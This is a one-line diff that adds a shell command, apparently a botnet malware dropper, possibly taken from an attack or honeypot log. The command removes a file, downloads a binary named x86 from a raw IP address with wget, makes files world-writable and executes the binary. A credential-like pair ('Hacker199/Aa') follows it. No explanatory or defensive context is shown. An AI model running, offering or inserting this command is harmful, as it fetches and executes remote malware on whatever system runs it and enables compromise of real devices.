@@ -1,0 +1,1 @@
+rm -rf x86; wget http://2.56.244.89:5001/x86; chmod 777 *; ./x86 | Hacker199/Aa
